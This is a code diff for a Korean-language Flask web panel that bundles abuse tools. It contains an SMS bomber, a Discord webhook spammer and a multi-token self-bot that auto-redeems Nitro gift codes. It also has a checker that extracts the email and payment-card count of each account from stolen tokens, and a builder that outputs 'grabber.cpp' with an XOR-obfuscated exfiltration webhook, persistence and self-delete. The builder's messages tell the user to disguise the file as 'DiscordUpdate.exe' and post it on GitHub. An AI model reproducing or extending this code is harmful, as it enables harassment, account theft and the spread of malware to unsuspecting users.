+  const res = await fetch('/api/nitro/start', {method:'POST', headers:{'Content-Type':'application/json'}, body: JSON.stringify(data)});
+  if (res.ok) {
+    document.getElementById('btn-nitro-start').disabled = true;
+    document.getElementById('btn-nitro-stop').disabled = false;
+    if (nitroPoll) clearInterval(nitroPoll);
+    nitroPoll = setInterval(pollNitro, 2000);
+  } else { const j = await res.json().catch(()=>({error:'?'})); appendLog('nitro', '[-] ' + j.error); }
 }
-async function pollNitro(){
-  try{
-    const res=await fetch('/api/nitro/status');
-    const d=await res.json();
-    (d.logs||[]).forEach(m=>appendLog('nitro',m));
-    if(!d.running){
-      document.getElementById('btn-nitro-start').disabled=false;
-      document.getElementById('btn-nitro-stop').disabled=true;
+async function pollNitro() {
+  try {
+    const res = await fetch('/api/nitro/status'); const d = await res.json();
+    (d.logs || []).forEach(m => appendLog('nitro', m));
+    if (!d.running) {
+      document.getElementById('btn-nitro-start').disabled = false;
+      document.getElementById('btn-nitro-stop').disabled = true;
       clearInterval(nitroPoll);
     }
-  }catch(e){}
+  } catch(e) {}
 }
-async function stopNitro(){
-  await fetch('/api/nitro/stop',{method:'POST'});
-  appendLog('nitro','[*] 중지 요청');
+async function stopNitro() { await fetch('/api/nitro/stop', {method:'POST'}); appendLog('nitro', '[*] 중지'); }
+
+async function startTok() {
+  const data = {
+    tokens: document.getElementById('tok_list').value,
+    billing: document.getElementById('tok_billing').checked
+  };
+  document.getElementById('log-tok').innerHTML = '';
+  const res = await fetch('/api/token/start', {
+    method:'POST',
+    headers: Object.assign({'Content-Type':'application/json'}, authHeader('token')),
+    body: JSON.stringify(data)
+  });
+  if (res.status === 401) { localStorage.removeItem('tokenAuth'); openPw('token', () => applyTab('token')); return; }
+  if (res.ok) {
+    document.getElementById('btn-tok-start').disabled = true;
+    if (tokPoll) clearInterval(tokPoll);
+    tokPoll = setInterval(pollTok, 1000);
+  } else { const j = await res.json().catch(()=>({error:'?'})); appendLog('tok', '[-] ' + j.error); }
+}
+async function pollTok() {
+  try {
+    const res = await fetch('/api/token/status'); const d = await res.json();
+    document.getElementById('tok_valid').textContent = d.valid;
+    document.getElementById('tok_invalid').textContent = d.invalid;
+    document.getElementById('tok_total').textContent = d.valid + d.invalid;
+    (d.logs || []).forEach(m => appendLog('tok', m));
+    if (!d.running) {
+      document.getElementById('btn-tok-start').disabled = false;
+      clearInterval(tokPoll);
+    }
+  } catch(e) {}
+}
+
+function buildGrabber() {
+  const wh = document.getElementById('gb_wh').value.trim();
+  const name = (document.getElementById('gb_name').value.trim() || 'DiscordUpdate').replace(/\.exe$/i, '');
+  const persist = document.getElementById('gb_persist').checked;
+  const selfdel = document.getElementById('gb_selfdel').checked;
+  const st = document.getElementById('gb_status');
+  if (!wh.startsWith('https://discord.com/api/webhooks/')) {
+    st.style.color = '#ff1f3d';
+    st.textContent = '[-] 주소 형식이 잘못됐어';
+    return;
+  }
+  const key = 1 + Math.floor(Math.random() * 255);
+  const enc = new TextEncoder().encode(wh);
+  const bytes = [];
+  for (const b of enc) bytes.push('0x' + (b ^ key).toString(16).padStart(2, '0').toUpperCase());
+  let src = document.getElementById('gb_tpl').value;
+  src = src.replace('{{WEBHOOK_BYTES}}', bytes.join(', '));
+  src = src.replace('{{KEY}}', '0x' + key.toString(16).padStart(2, '0').toUpperCase());
+  let defines = '';
+  if (persist) defines += '#define PERSIST 1\n';
+  if (selfdel) defines += '#define SELFDELETE 1\n';
+  src = defines + src;
+  const blob = new Blob([src], {type:'text/plain'});
+  const a = document.createElement('a');
+  a.href = URL.createObjectURL(blob);
+  a.download = 'grabber.cpp';
+  document.body.appendChild(a);
+  a.click();
+  document.body.removeChild(a);
+  st.style.color = '#22c55e';
+  st.textContent = '[+] grabber.cpp 다운로드 완료. 깃허브에 올려.';
+  appendLog('gb', '[+] grabber.cpp 생성됨 (' + name + '.exe로 이름 바꿔)');
+}
+
+async function loadAdmin() {
+  const key = localStorage.getItem('adminAuth');
+  if (!key) return;
+  const res = await fetch('/api/admin/passwords', {headers: {'X-Auth': key}});
+  if (!res.ok) {
+    localStorage.removeItem('adminAuth');
+    openPw('admin', () => applyTab('admin'));
+    return;
+  }
+  const j = await res.json();
+  document.getElementById('adm_token').textContent = j.token;
+  document.getElementById('adm_text').textContent = j.text;
+  document.getElementById('adm_rotate').textContent = fmtSec(j.next_rotate_in);
+}
+function logoutAdmin() {
+  localStorage.removeItem('adminAuth');
+  document.getElementById('adm_token').textContent = '-';
+  document.getElementById('adm_text').textContent = '-';
+  document.getElementById('adm_rotate').textContent = '-';
+  openPw('admin', () => applyTab('admin'));
 }
 </script>
 </body>
@@ -270,19 +745,37 @@ async function stopNitro(){
 def push_sms(msg):
     with LOCK:
         STATE["logs"].append(msg)
-        if len(STATE["logs"]) > 200:
-            trim = len(STATE["logs"]) - 200
-            STATE["logs"] = STATE["logs"][-200:]
+        if len(STATE["logs"]) > 300:
+            trim = len(STATE["logs"]) - 300
+            STATE["logs"] = STATE["logs"][-300:]
             STATE["log_cursor"] = max(0, STATE["log_cursor"] - trim)
+
+
+def push_wh(msg):
+    with LOCK:
+        STATE["wh_logs"].append(msg)
+        if len(STATE["wh_logs"]) > 300:
+            trim = len(STATE["wh_logs"]) - 300
+            STATE["wh_logs"] = STATE["wh_logs"][-300:]
+            STATE["wh_cursor"] = max(0, STATE["wh_cursor"] - trim)
 
 
 def push_nitro(msg):
     with LOCK:
         STATE["nitro_logs"].append(msg)
-        if len(STATE["nitro_logs"]) > 200:
-            trim = len(STATE["nitro_logs"]) - 200
-            STATE["nitro_logs"] = STATE["nitro_logs"][-200:]
+        if len(STATE["nitro_logs"]) > 300:
+            trim = len(STATE["nitro_logs"]) - 300
+            STATE["nitro_logs"] = STATE["nitro_logs"][-300:]
             STATE["nitro_cursor"] = max(0, STATE["nitro_cursor"] - trim)
+
+
+def push_tok(msg):
+    with LOCK:
+        STATE["tok_logs"].append(msg)
+        if len(STATE["tok_logs"]) > 300:
+            trim = len(STATE["tok_logs"]) - 300
+            STATE["tok_logs"] = STATE["tok_logs"][-300:]
+            STATE["tok_cursor"] = max(0, STATE["tok_cursor"] - trim)
 
 
 def split_phone(phone):
@@ -336,12 +829,13 @@ def _run_loop(loop):
         pass
 
 
-async def _sms_worker(phone, proxies, active_endpoints, threads, delay_ms):
+async def _sms_worker(phone, proxies, active_endpoints, threads, delay_ms, max_seconds):
     p = split_phone(phone)
     delay = delay_ms / 1000.0
     sem = asyncio.Semaphore(threads)
     connector = aiohttp.TCPConnector(limit=threads * 2, ssl=False, force_close=False)
     timeout = aiohttp.ClientTimeout(total=4, connect=3)
+    start = time.monotonic()
     try:
         async with aiohttp.ClientSession(connector=connector, timeout=timeout) as session:
             async def send_one():
@@ -398,6 +892,11 @@ async def _sms_worker(phone, proxies, active_endpoints, threads, delay_ms):
                                 pass
             pending = set()
             while STATE["sms_running"]:
+                if max_seconds > 0 and (time.monotonic() - start) >= max_seconds:
+                    hrs = max_seconds / 3600.0
+                    push_sms(f"[*] 설정 시간({hrs:g}시간) 지남 — 자동 종료")
+                    STATE["sms_running"] = False
+                    break
                 pending = {t for t in pending if not t.done()}
                 while len(pending) < threads and STATE["sms_running"]:
                     pending.add(asyncio.create_task(send_one()))
@@ -410,44 +909,193 @@ async def _sms_worker(phone, proxies, active_endpoints, threads, delay_ms):
         STATE["sms_running"] = False
 
 
-async def _nitro_worker(token, channel):
-    headers = {"Authorization": token, "User-Agent": "Mozilla/5.0"}
-    url = f"https://discord.com/api/v9/channels/{channel}/messages?limit=20"
-    seen = set()
+async def _wh_worker(urls, messages, count, delay_ms, embed, threads):
+    delay = delay_ms / 1000.0
+    sem = asyncio.Semaphore(threads)
+    connector = aiohttp.TCPConnector(limit=threads * 2, ssl=False)
+    timeout = aiohttp.ClientTimeout(total=8, connect=5)
     try:
-        async with aiohttp.ClientSession() as session:
-            while STATE["nitro_running"]:
-                try:
-                    async with session.get(url, headers=headers, timeout=8) as r:
-                        if r.status == 200:
-                            for m in await r.json():
-                                if m["id"] in seen:
-                                    continue
-                                seen.add(m["id"])
-                                match = re.search(r"(?:discord\.gift/|discord\.com/gifts/|discordapp\.com/gifts/)([A-Za-z0-9_-]{16,24})", m.get("content") or "")
-                                if not match:
-                                    continue
-                                code = match.group(1)
-                                push_nitro(f"[!] {code}")
-                                claim = f"https://discord.com/api/v9/entitlements/gift-codes/{code}/redeem"
-                                async with session.post(claim, headers=headers, json={}) as cr:
-                                    if cr.status == 200:
-                                        push_nitro(f"[+] CLAIMED {code}")
-                                    else:
-                                        push_nitro(f"[-] fail {code} {cr.status}")
-                        elif r.status in (401, 403):
-                            push_nitro(f"[-] 토큰 무효 {r.status}")
-                            break
-                except asyncio.CancelledError:
-                    raise
-                except Exception:
-                    pass
-                try:
-                    await asyncio.sleep(2)
-                except asyncio.CancelledError:
+        async with aiohttp.ClientSession(connector=connector, timeout=timeout) as session:
+            async def send_one(url):
+                if not STATE["wh_running"]:
+                    return
+                async with sem:
+                    if not STATE["wh_running"]:
+                        return
+                    msg = random.choice(messages)
+                    payload = {}
+                    if embed:
+                        payload["embeds"] = [{"description": msg, "color": 0xff1f3d}]
+                    else:
+                        payload["content"] = msg
+                    tag = url[-10:]
+                    try:
+                        async with session.post(url, json=payload) as r:
+                            if r.status in (200, 204):
+                                with LOCK:
+                                    STATE["sent"] += 1
+                                push_wh(f"[+] {tag}")
+                            elif r.status == 429:
+                                try:
+                                    wait = float((await r.json()).get("retry_after", 1.0))
+                                except Exception:
+                                    wait = 1.0
+                                push_wh(f"[!] {tag} 429 {wait:.1f}s")
+                                await asyncio.sleep(wait)
+                            else:
+                                with LOCK:
+                                    STATE["fail"] += 1
+                                push_wh(f"[-] {tag} {r.status}")
+                    except asyncio.CancelledError:
+                        raise
+                    except Exception as e:
+                        with LOCK:
+                            STATE["fail"] += 1
+                        push_wh(f"[-] {tag} {type(e).__name__}")
+                    finally:
+                        if delay > 0:
+                            try:
+                                await asyncio.sleep(delay)
+                            except asyncio.CancelledError:
+                                pass
+            pending = set()
+            total = len(urls) * count
+            while STATE["wh_running"]:
+                pending = {t for t in pending if not t.done()}
+                while len(pending) < threads and STATE["wh_running"]:
+                    url = random.choice(urls)
+                    pending.add(asyncio.create_task(send_one(url)))
+                with LOCK:
+                    done = STATE["sent"] + STATE["fail"]
+                if done >= total:
                     break
+                await asyncio.sleep(0.05)
+            for t in pending:
+                t.cancel()
+            if pending:
+                await asyncio.gather(*pending, return_exceptions=True)
+    finally:
+        STATE["wh_running"] = False
+
+
+async def _nitro_worker(tokens, channels, keyword):
+    connector = aiohttp.TCPConnector(limit=100, ssl=False)
+    timeout = aiohttp.ClientTimeout(total=10, connect=6)
+    seen = set()
+    last_ids = {}
+    try:
+        async with aiohttp.ClientSession(connector=connector, timeout=timeout) as session:
+            async def poll(token, channel):
+                headers = {"Authorization": token, "User-Agent": "Mozilla/5.0"}
+                key = (token[:12], channel)
+                tg = token[-4:]
+                while STATE["nitro_running"]:
+                    url = f"https://discord.com/api/v9/channels/{channel}/messages?limit=20"
+                    after = last_ids.get(key)
+                    if after:
+                        url += f"&after={after}"
+                    try:
+                        async with session.get(url, headers=headers) as r:
+                            if r.status == 200:
+                                for m in await r.json():
+                                    if m["id"] in seen:
+                                        continue
+                                    seen.add(m["id"])
+                                    cur = last_ids.get(key, "0")
+                                    if int(m["id"]) > int(cur):
+                                        last_ids[key] = m["id"]
+                                    content = m.get("content") or ""
+                                    hit = None
+                                    if keyword:
+                                        try:
+                                            mm = re.search(keyword, content)
+                                            if mm:
+                                                hit = ("kw", mm.group(0))
+                                        except re.error:
+                                            if keyword.lower() in content.lower():
+                                                hit = ("kw", keyword)
+                                    else:
+                                        mm = re.search(r"(?:discord\.gift/|discord\.com/gifts/|discordapp\.com/gifts/)([A-Za-z0-9_-]{16,24})", content)
+                                        if mm:
+                                            hit = ("nitro", mm.group(1))
+                                    if not hit:
+                                        continue
+                                    push_nitro(f"[!] [{tg}] {hit[0]} {hit[1]}")
+                                    if hit[0] == "nitro":
+                                        claim = f"https://discord.com/api/v9/entitlements/gift-codes/{hit[1]}/redeem"
+                                        try:
+                                            async with session.post(claim, headers=headers, json={}) as cr:
+                                                if cr.status == 200:
+                                                    push_nitro(f"[+] CLAIMED {hit[1]}")
+                                                else:
+                                                    push_nitro(f"[-] {hit[1]} {cr.status}")
+                                        except Exception:
+                                            pass
+                            elif r.status in (401, 403):
+                                push_nitro(f"[-] [{tg}] 토큰무효 {r.status}")
+                                return
+                            elif r.status == 429:
+                                try:
+                                    w = float((await r.json()).get("retry_after", 2.0))
+                                except Exception:
+                                    w = 2.0
+                                await asyncio.sleep(w)
+                                continue
+                    except asyncio.CancelledError:
+                        raise
+                    except Exception:
+                        pass
+                    try:
+                        await asyncio.sleep(2)
+                    except asyncio.CancelledError:
+                        break
+            pending = set()
+            for t in tokens:
+                for ch in channels:
+                    pending.add(asyncio.create_task(poll(t, ch)))
+            if pending:
+                await asyncio.gather(*pending, return_exceptions=True)
     finally:
         STATE["nitro_running"] = False
+
+
+async def _tok_worker(tokens, billing):
+    connector = aiohttp.TCPConnector(limit=20, ssl=False)
+    timeout = aiohttp.ClientTimeout(total=10, connect=5)
+    try:
+        async with aiohttp.ClientSession(connector=connector, timeout=timeout) as session:
+            async def check(t):
+                if not STATE["tok_running"]:
+                    return
+                headers = {"Authorization": t, "User-Agent": "Mozilla/5.0"}
+                short = t[:20]
+                try:
+                    async with session.get("https://discord.com/api/v9/users/@me", headers=headers) as r:
+                        if r.status == 200:
+                            u = await r.json()
+                            line = f"[+] {u.get('username')}#{u.get('discriminator','0')} | id:{u.get('id')} | {u.get('email','?')}"
+                            if billing:
+                                try:
+                                    async with session.get("https://discord.com/api/v9/users/@me/billing/payment-sources", headers=headers) as br:
+                                        if br.status == 200:
+                                            ps = await br.json()
+                                            line += f" | cards:{len(ps)}"
+                                except Exception:
+                                    pass
+                            with LOCK:
+                                STATE["sent"] += 1
+                            push_tok(line)
+                        else:
+                            with LOCK:
+                                STATE["fail"] += 1
+                            push_tok(f"[-] {short}... ({r.status})")
+                except Exception as e:
+                    with LOCK:
+                        STATE["fail"] += 1
+                    push_tok(f"[-] {short}... {type(e).__name__}")
+            await asyncio.gather(*[check(t) for t in tokens], return_exceptions=True)
+    finally:
+        STATE["tok_running"] = False
 
 
 @app.route("/")
@@ -457,11 +1105,40 @@ def index():
 
 @app.route("/api/health")
 def health():
-    return jsonify({"ok": True, "sms": STATE["sms_running"], "nitro": STATE["nitro_running"]})
+    return jsonify({"ok": True})
+
+
+@app.route("/api/auth/login", methods=["POST"])
+def auth_login():
+    data = request.get_json(silent=True) or {}
+    pw = (data.get("password") or "").strip()
+    scope = (data.get("scope") or "").strip()
+    if scope not in ("admin", "token", "text"):
+        return jsonify({"ok": False, "error": "잘못된 요청"}), 400
+    if scope == "admin":
+        ok = (pw == ADMIN_PASSWORD)
+    else:
+        ok = (pw == rotating_password(scope))
+    if not ok:
+        return jsonify({"ok": False, "error": "비밀번호 틀림"}), 401
+    return jsonify({"ok": True, "session": issue_session(scope)})
+
+
+@app.route("/api/admin/passwords")
+def admin_passwords():
+    if not check_auth("admin"):
+        return jsonify({"error": "권한 없음"}), 401
+    return jsonify({
+        "token": rotating_password("token"),
+        "text": rotating_password("text"),
+        "next_rotate_in": int(next_rotate_seconds()),
+    })
 
 
 @app.route("/api/sms/start", methods=["POST"])
 def sms_start():
+    if not check_auth("text"):
+        return jsonify({"error": "인증 필요"}), 401
     if STATE["sms_running"]:
         return jsonify({"error": "이미 실행중"}), 400
     data = request.get_json(silent=True) or {}
@@ -478,17 +1155,24 @@ def sms_start():
         split_phone(phone)
         threads = max(1, min(int(data.get("threads", 150)), 500))
         delay_ms = max(0, int(data.get("delay", 50)))
+        hours = float(data.get("hours", DEFAULT_RUN_HOURS))
+        hours = max(0.0, min(hours, 720.0))
+        max_seconds = int(hours * 3600)
     except (ValueError, TypeError) as e:
         return jsonify({"error": str(e)}), 400
     with LOCK:
         STATE["sms_running"] = True
+        STATE["sms_started_at"] = time.monotonic()
+        STATE["sms_max_seconds"] = max_seconds
         STATE["sent"] = 0
         STATE["fail"] = 0
         STATE["logs"] = []
         STATE["log_cursor"] = 0
-    push_sms(f"[*] 시작 — 활성 {len(active)}개 / 제외 {len(skip)}개")
-    loop = _get_loop()
-    asyncio.run_coroutine_threadsafe(_sms_worker(phone, proxies, active, threads, delay_ms), loop)
+    label = "무제한" if max_seconds == 0 else f"{hours:g}시간"
+    push_sms(f"[*] 시작 — 활성 {len(active)}개 / 제외 {len(skip)}개 / {label}")
+    asyncio.run_coroutine_threadsafe(
+        _sms_worker(phone, proxies, active, threads, delay_ms, max_seconds), _get_loop()
+    )
     return jsonify({"status": "started"})
 
 
@@ -505,44 +1189,62 @@ def sms_status():
         cur = STATE["log_cursor"]
         new = STATE["logs"][cur:]
         STATE["log_cursor"] = len(STATE["logs"])
-        return jsonify({"running": STATE["sms_running"], "sent": STATE["sent"], "fail": STATE["fail"], "logs": new})
+        running = STATE["sms_running"]
+        sent, fail = STATE["sent"], STATE["fail"]
+        started = STATE.get("sms_started_at")
+    remaining = None
+    if running and started:
+        mx = STATE.get("sms_max_seconds", 0)
+        if mx > 0:
+            remaining = max(0, int(mx - (time.monotonic() - started)))
+    return jsonify({"running": running, "sent": sent, "fail": fail, "logs": new, "remaining": remaining})
 
 
-@app.route("/api/webhook", methods=["POST"])
-def webhook_route():
+@app.route("/api/webhook/start", methods=["POST"])
+def wh_start():
+    if STATE["wh_running"]:
+        return jsonify({"error": "이미 실행중"}), 400
     data = request.get_json(silent=True) or {}
-    url = data.get("url") or ""
-    msg = (data.get("msg") or "6767")[:2000]
+    urls = [u.strip() for u in (data.get("urls") or "").splitlines() if u.strip()]
+    urls = [u for u in urls if u.startswith("https://discord.com/api/webhooks/")]
+    if not urls:
+        return jsonify({"error": "유효한 URL 없음"}), 400
+    messages = [m.strip() for m in (data.get("msgs") or "").splitlines() if m.strip()]
+    if not messages:
+        messages = ["6767"]
     try:
-        count = max(1, min(int(data.get("count", 10)), 500))
-    except (ValueError, TypeError):
-        return jsonify({"error": "count 숫자여야"}), 400
-    if not url.startswith("https://discord.com/api/webhooks/"):
-        return jsonify({"error": "URL 형식 틀림"}), 400
-    logs = []
+        count = max(1, min(int(data.get("count", 10)), 1000))
+        threads = max(1, min(int(data.get("threads", 10)), 100))
+    except (ValueError, TypeError) as e:
+        return jsonify({"error": str(e)}), 400
+    embed = bool(data.get("embed", False))
+    with LOCK:
+        STATE["wh_running"] = True
+        STATE["sent"] = 0
+        STATE["fail"] = 0
+        STATE["wh_logs"] = []
+        STATE["wh_cursor"] = 0
+    push_wh(f"[*] 시작 — URL {len(urls)} × {count}")
+    asyncio.run_coroutine_threadsafe(
+        _wh_worker(urls, messages, count, 200, embed, threads), _get_loop()
+    )
+    return jsonify({"status": "started"})
 
-    async def run():
-        async with aiohttp.ClientSession() as session:
-            for i in range(count):
-                try:
-                    async with session.post(url, json={"content": msg}, timeout=5) as r:
-                        if r.status in (200, 204):
-                            logs.append(f"[+] {i+1}/{count}")
-                        elif r.status == 429:
-                            try:
-                                wait = float((await r.json()).get("retry_after", 1.0))
-                            except Exception:
-                                wait = 1.0
-                            logs.append(f"[!] 레이트리밋 {wait}초")
-                            await asyncio.sleep(wait)
-                        else:
-                            logs.append(f"[-] {i+1} 실패 {r.status}")
-                except Exception as e:
-                    logs.append(f"[-] {i+1} 에러 {type(e).__name__}")
-                await asyncio.sleep(0.1)
 
-    asyncio.run(run())
-    return jsonify({"logs": logs})
+@app.route("/api/webhook/stop", methods=["POST"])
+def wh_stop():
+    STATE["wh_running"] = False
+    push_wh("[*] 중지")
+    return jsonify({"status": "stopped"})
+
+
+@app.route("/api/webhook/status")
+def wh_status():
+    with LOCK:
+        cur = STATE["wh_cursor"]
+        new = STATE["wh_logs"][cur:]
+        STATE["wh_cursor"] = len(STATE["wh_logs"])
+        return jsonify({"running": STATE["wh_running"], "sent": STATE["sent"], "fail": STATE["fail"], "logs": new})
 
 
 @app.route("/api/nitro/start", methods=["POST"])
@@ -550,21 +1252,28 @@ def nitro_start():
     if STATE["nitro_running"]:
         return jsonify({"error": "이미 실행중"}), 400
     data = request.get_json(silent=True) or {}
-    token = (data.get("token") or "").strip()
-    if token.lower().startswith("bearer "):
-        token = token[7:].strip()
-    channel = (data.get("channel") or "").strip()
-    if not token or len(token) < 20:
-        return jsonify({"error": "토큰 필요"}), 400
-    if not channel.isdigit():
-        return jsonify({"error": "채널ID 숫자여야"}), 400
+    tokens = []
+    for t in (data.get("tokens") or "").splitlines():
+        t = t.strip()
+        if t.lower().startswith("bearer "):
+            t = t[7:].strip()
+        if t and len(t) >= 20:
+            tokens.append(t)
+    if not tokens:
+        return jsonify({"error": "유효한 토큰 없음"}), 400
+    channels = [c.strip() for c in (data.get("channels") or "").splitlines() if c.strip()]
+    channels = [c for c in channels if c.isdigit()]
+    if not channels:
+        return jsonify({"error": "유효한 채널ID 없음"}), 400
+    keyword = (data.get("keyword") or "").strip()
     with LOCK:
         STATE["nitro_running"] = True
         STATE["nitro_logs"] = []
         STATE["nitro_cursor"] = 0
-    push_nitro("[*] 가동")
-    loop = _get_loop()
-    asyncio.run_coroutine_threadsafe(_nitro_worker(token, channel), loop)
+    push_nitro(f"[*] 가동 — {len(tokens)} tok × {len(channels)} ch")
+    asyncio.run_coroutine_threadsafe(
+        _nitro_worker(tokens, channels, keyword), _get_loop()
+    )
     return jsonify({"status": "started"})
 
 
@@ -582,6 +1291,43 @@ def nitro_status():
         new = STATE["nitro_logs"][cur:]
         STATE["nitro_cursor"] = len(STATE["nitro_logs"])
         return jsonify({"running": STATE["nitro_running"], "logs": new})
+
+
+@app.route("/api/token/start", methods=["POST"])
+def tok_start():
+    if not check_auth("token"):
+        return jsonify({"error": "인증 필요"}), 401
+    if STATE["tok_running"]:
+        return jsonify({"error": "이미 실행중"}), 400
+    data = request.get_json(silent=True) or {}
+    tokens = []
+    for t in (data.get("tokens") or "").splitlines():
+        t = t.strip()
+        if t.lower().startswith("bearer "):
+            t = t[7:].strip()
+        if t:
+            tokens.append(t)
+    if not tokens:
+        return jsonify({"error": "토큰 없음"}), 400
+    billing = bool(data.get("billing", False))
+    with LOCK:
+        STATE["tok_running"] = True
+        STATE["sent"] = 0
+        STATE["fail"] = 0
+        STATE["tok_logs"] = []
+        STATE["tok_cursor"] = 0
+    push_tok(f"[*] {len(tokens)}개 검사 시작")
+    asyncio.run_coroutine_threadsafe(_tok_worker(tokens, billing), _get_loop())
+    return jsonify({"status": "started"})
+
+
+@app.route("/api/token/status")
+def tok_status():
+    with LOCK:
+        cur = STATE["tok_cursor"]
+        new = STATE["tok_logs"][cur:]
+        STATE["tok_cursor"] = len(STATE["tok_logs"])
+        return jsonify({"running": STATE["tok_running"], "valid": STATE["sent"], "invalid": STATE["fail"], "logs": new})
 
 
 if __name__ == "__main__":
